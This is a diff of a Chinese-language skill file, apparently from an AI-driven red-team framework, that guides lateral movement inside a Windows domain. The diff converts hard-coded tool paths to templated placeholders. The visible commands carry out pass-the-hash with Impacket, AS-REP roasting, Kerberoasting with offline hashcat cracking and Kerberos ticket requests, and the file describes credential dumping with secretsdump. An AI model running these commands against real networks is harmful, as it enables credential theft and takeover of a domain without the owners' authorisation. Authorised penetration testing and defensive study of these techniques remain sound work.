@@ -3,8 +3,16 @@ name: lateral-movement
 description: 内网横向与提权：Impacket 套件（PtH/PsExec/WMI/DCOM/Kerberos/凭据转储）+ enum4linux/smbclient 信息枚举
 whenToUse: 已进内网，需要用已有凭据或哈希横向到其它主机、枚举域环境、dump 凭据、找域控路径
 role: internal
+phase: post
 enabled: true
+caps: [impacket.secretsdump, lateral.smb]
+asserts:
+  - bin: impacket-secretsdump
 ---
+
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
 
 # 内网横向与提权（Impacket 套件）
 
@@ -15,11 +23,11 @@ enabled: true
 
 | 工具 | 路径 | 用途 |
 | --- | --- | --- |
-| Impacket 套件 | `/usr/bin/impacket-*`（61 个命令） | 协议级横向、凭据转储、Kerberos 攻击 |
-| enum4linux | `/usr/bin/enum4linux` | SMB/域信息枚举（用户、共享、策略） |
-| smbclient | `/usr/bin/smbclient` | 共享浏览与读写 |
-| nbtscan | `/usr/bin/nbtscan` | NetBIOS 名称扫描 |
-| proxychains4 | `/usr/bin/proxychains4` | 走隧道访问内网（**只用 `-f` 临时配置**） |
+| Impacket 套件 | `{{bin:impacket-}}*`（61 个命令） | 协议级横向、凭据转储、Kerberos 攻击 |
+| enum4linux | `{{bin:enum4linux}}` | SMB/域信息枚举（用户、共享、策略） |
+| smbclient | `{{bin:smbclient}}` | 共享浏览与读写 |
+| nbtscan | `{{bin:nbtscan}}` | NetBIOS 名称扫描 |
+| proxychains4 | `{{bin:proxychains4}}` | 走隧道访问内网（**只用 `-f` 临时配置**） |
 
 ## 零、先做的事（信息决定打法）
 
@@ -82,11 +90,11 @@ impacket-mssqlclient -hashes :<NThash> <domain>/<user>@<target>
 ```bash
 # 1) 用户名枚举 + AS-REP 抓取（不需要密码，找不需要预认证的账号）
 impacket-GetNPUsers <domain>/ -usersfile runs/users.txt -dc-ip <DC_IP> -format hashcat -outputfile runs/asrep.txt
-hashcat -m 18200 runs/asrep.txt /usr/share/wordlists/rockyou.txt      # 离线破解
+hashcat -m 18200 runs/asrep.txt {{dir:wordlists}}/      # 离线破解
 
 # 2) Kerberoasting（找有 SPN 的服务账号，抓 TGS 离线破解）
 impacket-GetUserSPNs <domain>/<user>:<pass> -dc-ip <DC_IP> -request -outputfile runs/kerberoast.txt
-hashcat -m 13100 runs/kerberoast.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 runs/kerberoast.txt {{dir:wordlists}}/
 
 # 3) 票据申请与使用
 impacket-getTGT <domain>/<user>:<pass> -dc-ip <DC_IP>            # 申请 TGT → .ccache
